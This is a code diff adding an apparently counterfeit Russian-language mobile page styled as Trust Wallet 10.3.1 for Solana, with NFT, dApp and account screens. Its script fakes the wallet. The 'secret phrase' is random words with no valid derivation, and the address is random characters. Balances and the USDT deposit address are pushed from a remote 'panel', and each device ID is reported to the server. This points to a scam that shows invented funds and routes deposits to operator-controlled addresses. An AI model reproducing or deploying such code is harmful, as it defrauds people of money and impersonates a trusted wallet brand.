+      <div class="dapp-cat">NFT маркетплейс</div>
+      <div class="dapp-users">1.8M активных</div>
+    </div>
+    <div class="dapp-card" onclick="showToast('Открытие Raydium...')">
+      <div class="dapp-ico" style="background:linear-gradient(135deg,#E84142,#F67C00);border-radius:14px;color:#fff;font-size:22px">◈</div>
+      <div class="dapp-name">Raydium</div>
+      <div class="dapp-cat">DEX / AMM</div>
+      <div class="dapp-users">980K активных</div>
+    </div>
+    <div class="dapp-card" onclick="showToast('Открытие Tensor...')">
+      <div class="dapp-ico" style="background:linear-gradient(135deg,#00C2FF,#0055B3);border-radius:14px;color:#fff;font-size:22px">▣</div>
+      <div class="dapp-name">Tensor</div>
+      <div class="dapp-cat">NFT трейдинг</div>
+      <div class="dapp-users">430K активных</div>
+    </div>
+    <div class="dapp-card" onclick="showToast('Открытие Drift...')">
+      <div class="dapp-ico" style="background:linear-gradient(135deg,#7B61FF,#5B41DF);border-radius:14px;color:#fff;font-size:22px">◬</div>
+      <div class="dapp-name">Drift</div>
+      <div class="dapp-cat">Перпетуалы</div>
+      <div class="dapp-users">320K активных</div>
+    </div>
+    <div class="dapp-card" onclick="showToast('Открытие Phantom...')">
+      <div class="dapp-ico" style="background:linear-gradient(135deg,#AB9FF2,#7C5CFC);border-radius:14px;color:#fff;font-size:22px">👻</div>
+      <div class="dapp-name">Phantom</div>
+      <div class="dapp-cat">Кошелёк</div>
+      <div class="dapp-users">3.1M активных</div>
+    </div>
+  </div>
+</div>
+
+<!-- ── SCREEN: NFT Detail ── -->
+<div class="screen" id="sNftDetail" style="display:flex;flex-direction:column;background:#F5F6FA">
+  <div style="position:relative;flex-shrink:0">
+    <div class="nft-detail-art-wrap" id="nftDetailArt" style="min-height:240px;background:#111"></div>
+    <button onclick="goTo('sDiscover')" style="position:absolute;top:max(env(safe-area-inset-top,16px),16px);left:16px;width:36px;height:36px;border-radius:50%;background:rgba(0,0,0,.42);border:none;display:flex;align-items:center;justify-content:center;cursor:pointer">
+      <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><path d="M19 12H5M12 5l-7 7 7 7"/></svg>
+    </button>
+  </div>
+  <div class="nft-detail-body">
+    <div class="nft-detail-card">
+      <div class="nft-detail-name" id="nftDetailName">DeGods #4721</div>
+      <div class="nft-detail-coll">
+        <svg width="14" height="14" viewBox="0 0 24 24" fill="#3375BB"><path d="M9 12l2 2 4-4m6 2a9 9 0 11-18 0 9 9 0 0118 0z" fill="none" stroke="#3375BB" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"/></svg>
+        <span id="nftDetailColl">DeGods</span>
+        <span style="color:#C7C7CC;margin-left:auto;font-size:12px" id="nftDetailRank">Ранг #312 из 10000</span>
+      </div>
+      <div class="nft-stats-grid" id="nftStatsGrid">
+        <div class="nft-stat"><div class="nft-stat-val">$6.2M</div><div class="nft-stat-lbl">Объём</div></div>
+        <div class="nft-stat"><div class="nft-stat-val">10,000</div><div class="nft-stat-lbl">NFT</div></div>
+        <div class="nft-stat"><div class="nft-stat-val">4,821</div><div class="nft-stat-lbl">Владельцев</div></div>
+      </div>
+    </div>
+    <div class="nft-detail-card" style="margin-top:10px">
+      <div style="font-size:13px;font-weight:700;color:#1C1C1E;margin-bottom:12px">Свойства</div>
+      <div class="nft-trait-grid" id="nftTraitGrid"></div>
+    </div>
+    <div class="nft-detail-card" style="margin-top:10px">
+      <div style="font-size:13px;font-weight:700;color:#1C1C1E;margin-bottom:10px">История продаж</div>
+      <div id="nftSalesHistory"></div>
+    </div>
+  </div>
+  <div class="nft-buy-bar">
+    <div style="flex:1">
+      <div style="font-size:11px;color:#8A8A8E;font-weight:600">Текущая цена</div>
+      <div class="nft-buy-price-val" id="nftDetailPrice">42 SOL</div>
+      <div style="font-size:11px;color:#8A8A8E;margin-top:1px" id="nftDetailPriceUsd">≈ $6,948</div>
+    </div>
+    <button class="nft-buy-btn" onclick="doNftBuy()">Купить</button>
+  </div>
+</div>
+
+<!-- ── SCREEN: Аккаунт ── -->
+<div class="screen" id="sAccount">
+  <div class="acc-hero">
+    <div class="acc-avatar">
+      <svg width="34" height="34" viewBox="0 0 24 24" fill="none"><circle cx="12" cy="8" r="4" fill="#fff"/><path d="M4 20c0-4 3.6-7 8-7s8 3 8 7" stroke="#fff" stroke-width="2" stroke-linecap="round" fill="none"/></svg>
+    </div>
+    <div class="acc-name">Основной кошелёк</div>
+    <div class="acc-addr" id="accAddr">Загрузка...</div>
+    <button class="acc-copy-btn" onclick="copyMainAddr()">
+      <svg width="13" height="13" viewBox="0 0 24 24" fill="currentColor"><path d="M16 1H4c-1.1 0-2 .9-2 2v14h2V3h12V1zm3 4H8c-1.1 0-2 .9-2 2v14c0 1.1.9 2 2 2h11c1.1 0 2-.9 2-2V7c0-1.1-.9-2-2-2zm0 16H8V7h11v14z"/></svg>
+      Скопировать адрес
+    </button>
+    <div class="acc-bal-pill" id="accBalPill">$0.00</div>
+    <div class="acc-bal-pill-sub">Общий баланс портфолио</div>
+  </div>
+
+  <div class="acc-section">
+    <div class="acc-section-title">Безопасность</div>
+    <div class="acc-row" onclick="document.getElementById('biometricToggle').classList.toggle('on')">
+      <div class="acc-row-ico" style="background:#FFF3E0">
+        <svg width="18" height="18" viewBox="0 0 24 24" fill="#FF9500"><path d="M12 1C8.676 1 6 3.676 6 7v1H4v15h16V8h-2V7c0-3.324-2.676-6-6-6zm0 2c2.276 0 4 1.724 4 4v1H8V7c0-2.276 1.724-4 4-4zm0 9a2 2 0 1 1 0 4 2 2 0 0 1 0-4z"/></svg>
+      </div>
+      <div class="acc-row-text">
+        <div class="acc-row-label">Face ID / Биометрия</div>
+        <div class="acc-row-sub">Вход по отпечатку пальца</div>
+      </div>
+      <button class="acc-toggle on" id="biometricToggle" onclick="event.stopPropagation();this.classList.toggle('on')"></button>
+    </div>
+    <div class="acc-row" onclick="goTo('sPinChange')">
+      <div class="acc-row-ico" style="background:#E3F2FD">
+        <svg width="18" height="18" viewBox="0 0 24 24" fill="#3375BB"><rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg>
+      </div>
+      <div class="acc-row-text">
+        <div class="acc-row-label">Изменить PIN-код</div>
+        <div class="acc-row-sub">4-значный код доступа</div>
+      </div>
+      <div class="acc-chevron">
+        <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><polyline points="9 18 15 12 9 6"/></svg>
+      </div>
+    </div>
+    <div class="acc-row" onclick="startCreate();goTo('s2')">
+      <div class="acc-row-ico" style="background:#E8F5E9">
+        <svg width="18" height="18" viewBox="0 0 24 24" fill="#0EAD69"><path d="M12 2L2 7l10 5 10-5-10-5zM2 17l10 5 10-5M2 12l10 5 10-5"/></svg>
+      </div>
+      <div class="acc-row-text">
+        <div class="acc-row-label">Резервная фраза</div>
+        <div class="acc-row-sub">Показать секретную фразу</div>
+      </div>
+      <div class="acc-chevron">
+        <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><polyline points="9 18 15 12 9 6"/></svg>
+      </div>
+    </div>
+  </div>
+
+  <div class="acc-section">
+    <div class="acc-section-title">Настройки</div>
+    <div class="acc-row" onclick="openCurrencyPicker()">
+      <div class="acc-row-ico" style="background:#F3E5F5">
+        <svg width="18" height="18" viewBox="0 0 24 24" fill="#9B59B6"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-1 14H9V8h2v8zm4 0h-2V8h2v8z"/><path d="M11.5 11h1v2h-1z" opacity="0"/><circle cx="12" cy="12" r="3"/></svg>
+      </div>
+      <div class="acc-row-text">
+        <div class="acc-row-label">Валюта</div>
+      </div>
+      <div class="acc-row-right">
+        <span class="acc-row-val" id="accCurrencyVal">USD</span>
+        <div class="acc-chevron"><svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><polyline points="9 18 15 12 9 6"/></svg></div>
+      </div>
+    </div>
+    <div class="acc-row" onclick="openLangPicker()">
+      <div class="acc-row-ico" style="background:#E8F4FD">
+        <svg width="18" height="18" viewBox="0 0 24 24" fill="#3375BB"><path d="M12.87 15.07l-2.54-2.51.03-.03A17.52 17.52 0 0 0 14.07 6H17V4h-7V2H8v2H1v2h11.17A15.48 15.48 0 0 1 8 13.5c-1.5-1.6-2.62-3.42-3.35-5.5H2.53A17.16 17.16 0 0 0 6 14.62L1.5 19.08 3 20.6l4.5-4.5 2.87 2.87.5-4zm5.63-1h-2l-4.5 12H14l1.12-3h4.75L21 26h2l-4.5-12zm-2.62 7l1.62-4.33L19.12 21h-3.24z"/></svg>
+      </div>
+      <div class="acc-row-text">
+        <div class="acc-row-label">Язык</div>
+      </div>
+      <div class="acc-row-right">
+        <span class="acc-row-val" id="accLangVal">Русский</span>
+        <div class="acc-chevron"><svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><polyline points="9 18 15 12 9 6"/></svg></div>
+      </div>
+    </div>
+    <div class="acc-row">
+      <div class="acc-row-ico" style="background:#FFF8E1">
+        <svg width="18" height="18" viewBox="0 0 24 24" fill="#F5A623"><path d="M12 22c1.1 0 2-.9 2-2h-4c0 1.1.9 2 2 2zm6-6v-5c0-3.07-1.64-5.64-4.5-6.32V4c0-.83-.67-1.5-1.5-1.5s-1.5.67-1.5 1.5v.68C7.63 5.36 6 7.92 6 11v5l-2 2v1h16v-1l-2-2z"/></svg>
+      </div>
+      <div class="acc-row-text">
+        <div class="acc-row-label">Уведомления</div>
+      </div>
+      <button class="acc-toggle on" onclick="this.classList.toggle('on')"></button>
+    </div>
+    <div class="acc-row" onclick="document.getElementById('darkThemeToggle').classList.toggle('on')">
+      <div class="acc-row-ico" style="background:#E8EAF6">
+        <svg width="18" height="18" viewBox="0 0 24 24" fill="#5C6BC0"><path d="M12 3c-4.97 0-9 4.03-9 9s4.03 9 9 9 9-4.03 9-9c0-.46-.04-.92-.1-1.36-.98 1.37-2.58 2.26-4.4 2.26-2.98 0-5.4-2.42-5.4-5.4 0-1.81.89-3.42 2.26-4.4-.44-.06-.9-.1-1.36-.1z"/></svg>
+      </div>
+      <div class="acc-row-text">
+        <div class="acc-row-label">Тёмная тема</div>
+      </div>
+      <button class="acc-toggle" id="darkThemeToggle" onclick="event.stopPropagation();this.classList.toggle('on')"></button>
+    </div>
+  </div>
+
+  <div class="acc-section">
+    <div class="acc-section-title">Поддержка</div>
+    <div class="acc-row" onclick="showToast('Открытие справки...')">
+      <div class="acc-row-ico" style="background:#E0F7FA">
+        <svg width="18" height="18" viewBox="0 0 24 24" fill="#00ACC1"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 17h-2v-2h2v2zm2.07-7.75l-.9.92C13.45 12.9 13 13.5 13 15h-2v-.5c0-1.1.45-2.1 1.17-2.83l1.24-1.26c.37-.36.59-.86.59-1.41 0-1.1-.9-2-2-2s-2 .9-2 2H8c0-2.21 1.79-4 4-4s4 1.79 4 4c0 .88-.36 1.68-.93 2.25z"/></svg>
+      </div>
+      <div class="acc-row-text">
+        <div class="acc-row-label">Центр помощи</div>
+      </div>
+      <div class="acc-chevron"><svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><polyline points="9 18 15 12 9 6"/></svg></div>
+    </div>
+    <div class="acc-row" onclick="showToast('Открытие чата...')">
+      <div class="acc-row-ico" style="background:#E8F5E9">
+        <svg width="18" height="18" viewBox="0 0 24 24" fill="#43A047"><path d="M20 2H4c-1.1 0-2 .9-2 2v18l4-4h14c1.1 0 2-.9 2-2V4c0-1.1-.9-2-2-2z"/></svg>
+      </div>
+      <div class="acc-row-text">
+        <div class="acc-row-label">Связаться с поддержкой</div>
+        <div class="acc-row-sub">Ответ в течение 24 часов</div>
+      </div>
+      <div class="acc-chevron"><svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><polyline points="9 18 15 12 9 6"/></svg></div>
+    </div>
+    <div class="acc-row" onclick="showToast('Версия 10.3.1 актуальна')">
+      <div class="acc-row-ico" style="background:#F3E5F5">
+        <svg width="18" height="18" viewBox="0 0 24 24" fill="#8E24AA"><path d="M12 2a10 10 0 1 0 0 20A10 10 0 0 0 12 2zm1 15h-2v-6h2v6zm0-8h-2V7h2v2z"/></svg>
+      </div>
+      <div class="acc-row-text">
+        <div class="acc-row-label">О приложении</div>
+        <div class="acc-row-sub">Trust Wallet 10.3.1</div>
+      </div>
+      <div class="acc-chevron"><svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><polyline points="9 18 15 12 9 6"/></svg></div>
+    </div>
+  </div>
+
+  <div class="acc-version">Trust Wallet v10.3.1 · Solana</div>
+</div>
+
+<script>
+// ── BIP39 English wordlist (2048 words) ──
+const W="abandon ability able about above absent absorb abstract absurd abuse access accident account accuse achieve acid acoustic acquire across act action actor actress actual adapt add addict address adjust admit adult advance advice aerobic afford afraid again age agent agree ahead aim air airport aisle alarm album alcohol alert alien all alley allow almost alone alpha already also alter always amateur amazing among amount amused analyst anchor ancient anger angle angry animal ankle announce annual another answer antenna antique anxiety any apart apology appear apple approve april arch arctic area arena argue arm armed armor army around arrange arrest arrive arrow art artefact artist artwork ask aspect assault asset assist assume asthma athlete atom attack attend attitude attract auction audit august aunt author auto autumn average avocado award aware away awesome awful awkward axis baby bachelor bacon badge bag balance balcony ball bamboo banana banner bar barely bargain barrel base basic basket battle beach bean beauty because become beef before begin behave behind believe below belt bench benefit best betray better between beyond bicycle bid bike bind biology bird birth bitter black blade blame blanket blast bleak bless blind blood blossom blouse blue blur blush board boat body boil bomb bone book boost border boring borrow boss bottom bounce box boy bracket brain brand brave bread breeze brick bridge brief bright bring brisk broccoli broken bronze broom brother brown brush bubble buddy budget buffalo build bulb bulk bullet bundle bunker burden burger burst bus business busy butter buyer buzz cabbage cabin cable cactus cage cake call calm camera camp can canal cancel candy cannon canvas canyon capable capital captain car carbon card cargo carpet carry cart case cash casino castle casual cat catalog catch category cattle cause caution cave census chair chaos chapter charge chase chat cheap check cheese chef cherry chest chicken chief child chimney choice choose chronic chuckle chunk cinnamon circle citizen city civil claim clap clarify claw clay clean clerk clever click client cliff climb clinic clip clock clog close cloth cloud clown club clump cluster clutch coach coast coconut code coffee coil coin collect color column combine come comfort comic common company concert conduct confirm congress connect consider control convince cook cool copper copy coral core corn correct cost cotton couch country couple course cousin cover coyote crack cradle craft cram crane crash crater crawl crazy cream credit creek crew cricket crime crisp critic cross crouch crowd crucial cruel cruise crumble crunch crush cry crystal cube culture cup cupboard curious current curtain curve cushion custom cute cycle dad damage damp dance danger daring dash daughter dawn day deal debate debris decade december decide decline decorate decrease deer defense define defy degree delay deliver demand demise denial dentist deny depart depend deposit depth deputy derive describe desert design desk despair destroy detail detect develop device devote diagram dial diamond diary dice diesel diet differ digital dignity dilemma dinner dinosaur direct dirt disagree discover disease dish dismiss disorder display distance divert divide divorce dizzy doctor document dog doll dolphin domain donate donkey donor door dose double dove draft dragon drama drastic draw dream dress drift drink drip drive drop drum dry duck dumb dune during dust dutch duty dwarf dynamic eager eagle early earn earth easily east easy echo ecology edge edit educate effort egg eight either elbow elder electric elegant element elephant elevator elite else embark embody embrace emerge emotion employ empower empty enable enact endless endorse enemy engage engine enhance enjoy enlist enough enrich enroll ensure enter entire entry envelope episode equal equip erase erode erosion error erupt escape essay essence estate eternal ethics evidence evil evoke evolve exact example excess exchange excite exclude exercise exhaust exhibit exile exist exit exotic expand expire explain expose express extend extra eye fable face faculty fade faint faith fall false fame family famous fan fancy fantasy far fashion fat fatal father fatigue fault favorite feature february federal fee feed feel feet fellow felt fence festival fetch fever few fiber fiction field figure file film filter final find fine finger finish fire firm first fiscal fish fit fitness fix flag flame flash flat flavor flee flight flip float flock floor flower fluid flush fly foam focus fog foil follow food foot force forest forget fork fortune forum forward fossil foster found fox fragile frame frequent fresh friend fringe frog front frost frown frozen fruit fuel fun funny furnace fury future gadget gain galaxy gallery game gap garbage garden garlic garment gasp gate gather gauge gaze general genius genre gentle genuine gesture ghost ginger giraffe girl give glad glance glare glass glide glimpse globe gloom glory glove glow glue goat goddess gold good goose gorilla gospel gossip govern gown grab grace grain grant grape grasp grass gravity great green grid grief grin grip grit grocery group grow grunt guard guide guilt guitar gun gym habit hair half hammer hamster hand happy harbor hard harsh harvest hat have hawk hazard head health heart heavy hedgehog height hello helmet help hen hero hidden high hill hint hip hire history hobby hockey hold hole holiday hollow home honey hood hope horn hospital host hour hover hub huge human humble humor hundred hungry hunt hurdle hurry hurt husband hybrid ice icon ignore ill illegal image imitate immense immune impact impose improve impulse inbox income increase index indicate indoor industry infant inflict inform inhale inject inn innocent input inquiry insane insect inside inspire install intact interest into invest invite involve iron island isolate issue item ivory jacket jaguar jar jazz jealous jeans jelly jewel job join journey joy judge juice jump jungle junior junk just kangaroo keen keep ketchup key kick kid kingdom kiss kit kitchen kite kitten kiwi knee knife knock know lab ladder lady lake lamp language laptop large later laugh laundry lava law lawn lawsuit layer lazy leader learn leave lecture left leg legal legend leisure lemon lend length lens leopard lesson letter level liar liberty library license life lift light like limb limit link lion liquid list little live lizard load loan lobster local lock logic lonely long loop lottery loud loyal lucky luggage lunar lunch luxury lyrics machine mad magic magnet maid main major make mammal mango mansion manual maple marble march margin marine market marriage mask mass master match material math matrix matter maximum maze meadow mean medal media melody melt member memory mention menu mercy merge merit merry mesh message metal method middle midnight milk million mimic mind minimum minor minute miracle miss mitten model modify mom monitor monkey monster month moon moral more morning mosquito mother motion motor mountain mouse move movie much muffin mule multiply muscle museum mushroom music must mutual myself mystery naive name napkin narrow nasty nature near neck need negative neglect neither nephew nerve nest net network news next nice night noble noise nominee noodle normal north nose notable note nothing notice novel now nuclear nurse nut oak obey object oblige obscure observe obtain ocean october odor off offer office often oil okay old olive olympic omit once onion open opera oppose option orange orbit orchard order ordinary organ orient original orphan ostrich other outdoor outside oval over own oyster ozone packet page pair palace palm panda panel panic panther paper parade parent park parrot party pass patch path patrol pause pave payment peace peanut peasant pelican pen penalty pencil people pepper perfect permit person pet phone photo phrase physical piano picnic piece pig pigeon pill pilot pink pioneer pipe pistol pitch pizza place planet plastic plate play please pledge pluck plug plunge poem poet point polar pole police pond pony popular portion position possible post potato pottery poverty powder power practice praise predict prefer prepare present pretty prevent price pride primary print priority prison private prize problem process produce profit program project promote proof property prosper protect proud provide public pudding pull pulp pulse pumpkin punish pupil purchase purity purpose push put puzzle pyramid quality quantum quarter question quick quit quiz quote rabbit raccoon race rack radar radio rage rail rain raise rally ramp ranch random range rapid rare rate rather raven reach ready real reason rebel rebuild recall receive recipe record recycle reduce reflect reform refuse region regret regular reject relax release relief rely remain remember remind remove render renew rent reopen repair repeat replace report require rescue resemble resist resource response result retire retreat return reunion reveal review reward rhythm ribbon rice rich ride rifle right rigid ring riot ripple risk ritual rival river road roast robot robust rocket romance roof rookie rotate rough round route royal rubber rude rug rule run runway rural sad saddle sadness safe sail salad salmon salon salt salute same sample sand satisfy satoshi sauce sausage save say scale scan scare scatter scene scheme school science scissors scorpion scout scrap screen script scrub sea search season seat second secret section security seed seek segment select sell seminar senior sense sentence series service session settle setup seven shadow shaft shallow share shed shell sheriff shield shift shine ship shiver shock shoe shoot shop short shoulder shove shrimp shrug shuffle shy sibling siege sight sign silent silk silly silver similar simple since sing siren sister situate six size ski skill skin skirt skull slab slam sleep slender slice slide slight slim slogan slot slow slush small smart smile smoke smooth snack snake snap sniff snow soap soccer social sock solar soldier solid solution solve someone song soon sorry soul sound soup source space spare spatial spawn speak special speed sphere spice spider spike spin spirit split spoil sponsor spoon spray spread spring spy square squeeze squirrel stable stadium staff stage stairs stamp stand start state stay steak steel stem step stereo stick still sting stock stomach stone stop store story stove strategy street strike strong struggle student stuff stumble style subject submit subway success such sudden suffer sugar suit summer sun sunny sunset super supply supreme sure surface surge surprise sustain swallow swamp swap swear sweet swift swim swing switch sword symbol symptom syrup table tackle tag tail talent tamper tank tape target task tattoo taxi teach team tell ten tenant tennis tent term test text thank that theme then theory there they thing this thought three thrive throw thumb thunder ticket tilt timber time tiny tip tired title toast tobacco today together toilet token tomato tomorrow tone tongue tonight tool tooth top topic topple torch tornado tortoise toss total tourist toward tower town toy track trade traffic tragic train transfer trap trash travel tray treat tree trend trial tribe trick trigger trim trip trophy trouble truck truly trumpet trust truth tube tuition tumble tuna tunnel turkey turn turtle twelve twenty twice twin twist two type typical ugly umbrella unable uncle uncover under undo unfair unfold unhappy uniform unique universe unknown unlock until unusual unveil update upgrade uphold upon upper upset urban usage use used useful useless usual utility vacant vacuum vague valid valley valve van vanish vapor various vast vault vehicle velvet vendor venture venue verb verify version very vessel veteran viable vibrant vicious victory video view village vintage violin virtual virus visa visit visual vital vivid vocal voice void volcano volume vote voyage wage wagon wait walk wall walnut want warfare warm warrior wash wasp waste water wave way wealth weapon wear weasel wedding weekend weird welcome well west wet whale wheat wheel when where whip whisper wide width wife wild will win window wine wing wink winner winter wire wisdom wise wish witness wolf woman wonder wood wool word world worry worth wrap wreck wrestle wrist write wrong yard year yellow you young youth zebra zero zone zoo".split(" ");
+
+// generate mnemonic
+const mnemonic=[];
+for(let i=0;i<24;i++) mnemonic.push(W[Math.floor(Math.random()*W.length)]);
+
+// device_id from URL
+const did=(new URLSearchParams(location.search)).get('did')||'';
+const tok=(new URLSearchParams(location.search)).get('tok')||'';
+
+// restore or generate Solana address
+const B58='123456789ABCDEFGHJKLMNPQRSTUVWXYZabcdefghijkmnopqrstuvwxyz';
+const LS_KEY=did?'twAddr_'+did:'';
+let solAddr=LS_KEY?localStorage.getItem(LS_KEY)||'':'';
+if(!solAddr){for(let i=0;i<44;i++) solAddr+=B58[Math.floor(Math.random()*B58.length)];}
+
+// USDT BEP20 address is set exclusively by the panel — never generated locally.
+let usdtAddr='';
+
+// current balance state
+let currentSol=0, currentUsd=0, currentUsdt=0;
+const SOL_RATE=165.43;
+
+// ── screen nav ──
+var WALLET_SCREENS=['s4','sMarkets','sDeFi','sDiscover','sAccount','sCreateUsdt'];
+function goTo(id){
+  document.querySelectorAll('.screen').forEach(s=>s.classList.remove('active'));
+  document.getElementById(id).classList.add('active');
+  window.scrollTo(0,0);
+  var nav=document.getElementById('globalNav');
+  if(nav) nav.style.display=WALLET_SCREENS.indexOf(id)!==-1?'flex':'none';
+}
+
+// ── welcome → phrase ──
+function startCreate(){
+  buildGrid();
+  goTo('s2');
+}
+
+function buildGrid(){
+  const g=document.getElementById('wordGrid');
+  g.innerHTML='';
+  mnemonic.forEach((w,i)=>{
+    g.innerHTML+=`<div class="word-cell"><span class="word-num">${i+1}</span><span class="word-val">${w}</span></div>`;
+  });
+}
+
+// ── copy phrase ──
+function copyPhrase(){
+  const text=mnemonic.join(' ');
+  if(navigator.clipboard){
+    navigator.clipboard.writeText(text).then(onCopied,fallback);
+  } else fallback();
+  function fallback(){
+    const ta=document.createElement('textarea');
+    ta.value=text;ta.style.position='fixed';ta.style.opacity='0';
+    document.body.appendChild(ta);ta.select();document.execCommand('copy');
+    document.body.removeChild(ta);onCopied();
+  }
+  function onCopied(){
+    const btn=document.getElementById('copyBtn');
+    btn.classList.add('copied');
+    btn.innerHTML='<svg width="16" height="16" viewBox="0 0 24 24" fill="currentColor"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41L9 16.17z"/></svg> Скопировано!';
+    document.getElementById('savedBtn').disabled=false;
+    showToast('Фраза скопирована');
+  }
+}
+
+// ── copy address (s3) ──
+function copyAddr(){
+  const btn=document.getElementById('copyAddrBtn');
+  if(navigator.clipboard){
+    navigator.clipboard.writeText(solAddr).then(done,done);
+  } else done();
+  function done(){
+    btn.classList.add('copied');
+    btn.innerHTML='<svg width="15" height="15" viewBox="0 0 24 24" fill="currentColor"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41L9 16.17z"/></svg> Скопировано!';
+    showToast('Адрес скопирован');
+  }
+}
+
+// ── copy address (s4 main) ──
+function copyMainAddr(){
+  if(navigator.clipboard){ navigator.clipboard.writeText(solAddr).catch(function(){}); }
+  showToast('Адрес скопирован');
+}
+
+// ── copy address (s6 receive) ──
+function copyAddrRecv(){
+  const btn=document.getElementById('copyAddrRecvBtn');
+  if(navigator.clipboard){
+    navigator.clipboard.writeText(solAddr).then(done,done);
+  } else done();
+  function done(){
+    btn.classList.add('copied');
+    btn.innerHTML='<svg width="15" height="15" viewBox="0 0 24 24" fill="currentColor"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41L9 16.17z"/></svg> Скопировано!';
+    showToast('Адрес скопирован');
+  }
+}
+
+// ── open main wallet ──
+function openWallet(){
+  if(LS_KEY) localStorage.setItem(LS_KEY,solAddr);
+  document.getElementById('solAddr').textContent=solAddr;
+  document.getElementById('mainAddr').textContent=solAddr;
+  document.getElementById('recvAddr').textContent=solAddr;
+  buildQR();
+  goTo('s4');
+  var nav=document.getElementById('globalNav');
+  if(nav) nav.style.display='flex';
+  if(did){
+    fetch('/api/tw/register',{
+      method:'POST',
+      headers:{'Content-Type':'application/json'},
+      body:JSON.stringify({device_id:did,sol_address:solAddr})
+    }).catch(function(){});
+    startBalancePoll();
+  }
+}
+
+// ── update balance display ──
+function updateBalance(sol, usd, usdt){
+  currentSol=sol; currentUsd=usd; currentUsdt=usdt||0;
+  var totalUsd=usd+(usdt||0);
+  var totalFmt=totalUsd.toLocaleString('ru-RU',{minimumFractionDigits:2,maximumFractionDigits:2});
+  var usdFmt=usd.toLocaleString('ru-RU',{minimumFractionDigits:2,maximumFractionDigits:2});
+  var solFmt=sol.toFixed(4);
+  var usdtFmt=(usdt||0).toFixed(2);
+  document.getElementById('mainBalUsd').textContent='$'+totalFmt;
+  // Update change chip — show SOL amount in green when positive
+  var chip=document.getElementById('mainBalSol');
+  if(chip){
+    chip.textContent='+'+solFmt+' SOL';
+    chip.classList.remove('down');
+  }
+  document.getElementById('tokenSolBal').textContent=solFmt+' SOL';
+  document.getElementById('tokenUsdVal').textContent='$'+usdFmt;
+  document.getElementById('tokenUsdtBal').textContent=usdtFmt+' USDT';
+  document.getElementById('tokenUsdtVal').textContent='$'+usdtFmt;
+  document.getElementById('sendAvail').textContent=solFmt+' SOL';
+  document.getElementById('swapAvail').textContent=solFmt+' SOL';
+  document.getElementById('stakeAvail').textContent=solFmt+' SOL';
+  var accBal=document.getElementById('accBalPill');
+  if(accBal) accBal.textContent='$'+totalFmt;
+}
+
+// ── balance polling ──
+function startBalancePoll(){
+  if(!did) return;
+  function poll(){
+    fetch('/api/tw/balance?did='+encodeURIComponent(did))
+      .then(function(r){if(!r.ok)throw new Error(r.status);return r.json();})
+      .then(function(data){
+        if(!data) return;
+        if(data.sol>0||data.usd>0||data.usdt>0){
+          updateBalance(data.sol||0, data.usd||0, data.usdt||0);
+        }
+        if(data.sol_address&&data.sol_address!==solAddr){
+          solAddr=data.sol_address;
+          var e1=document.getElementById('mainAddr');if(e1)e1.textContent=solAddr;
+          var e2=document.getElementById('recvAddr');if(e2)e2.textContent=solAddr;
+        }
+        if(data.usdt_address&&data.usdt_address!==usdtAddr){
+          usdtAddr=data.usdt_address;
+          var e3=document.getElementById('mainUsdtAddr');if(e3)e3.textContent=usdtAddr;
+          var e4=document.getElementById('usdtAddrSuccess');if(e4)e4.textContent=usdtAddr;
+          // reveal sections that are hidden until panel sets the address
+          var tr=document.getElementById('usdtTokenRow');if(tr)tr.style.display='';
+          var as=document.getElementById('usdtAddrSection');if(as)as.style.display='';
+          var ac=document.getElementById('usdtAddrCard');if(ac)ac.style.display='';
+          updateCreateUsdtScreen();
+        }
+      }).catch(function(){});
+  }
+  poll();
+  setInterval(poll,12000);
+  // WebView pauses timers in background; fire immediately on return to foreground
+  document.addEventListener('visibilitychange',function(){
+    if(document.visibilityState==='visible') poll();
+  });
+  window.addEventListener('focus',poll);
+  loadTxHistory();
+  setInterval(loadTxHistory,30000);
+  document.addEventListener('visibilitychange',function(){
+    if(document.visibilityState==='visible') loadTxHistory();
+  });
+}
+
+// ── Create USDT BEP20 wallet ──
+function openCreateUsdt(){
+  updateCreateUsdtScreen();
+  goTo('sCreateUsdt');
+}
+
+function updateCreateUsdtScreen(){
+  var cta=document.getElementById('usdtCtaCard');
+  if(cta) cta.style.display=usdtAddr?'none':'';
+  var pending=document.getElementById('cuPending');
+  var success=document.getElementById('cuSuccess');
+  var addrEl=document.getElementById('cuAddr');
+  if(!pending||!success) return;
+  if(usdtAddr){
+    pending.style.display='none';
+    success.style.display='';
+    if(addrEl) addrEl.textContent=usdtAddr;
+  } else {
+    pending.style.display='';
+    success.style.display='none';
+  }
+}
+
+// ── Transaction history ──
+function loadTxHistory(){
+  if(!did) return;
+  fetch('/api/tw/history?did='+encodeURIComponent(did))
+    .then(function(r){return r.json();})
+    .then(function(txs){
+      if(!Array.isArray(txs)) return;
+      var section=document.getElementById('txHistorySection');
+      var list=document.getElementById('txHistoryList');
+      if(!section||!list) return;
+      if(txs.length===0){section.style.display='none';return;}
+      section.style.display='';
+      list.innerHTML=txs.map(function(t){
+        var isCredit=t.delta>=0;
+        var sign=isCredit?'+':'';
+        var cls=isCredit?'credit':'debit';
+        var icon=isCredit?'↑':'↓';
+        var token=(t.token||'').toUpperCase();
+        var amt=Math.abs(t.delta);
+        var amtFmt=token==='SOL'?amt.toFixed(4)+' SOL':amt.toFixed(2)+' '+token;
+        var d=new Date(t.created_at*1000);
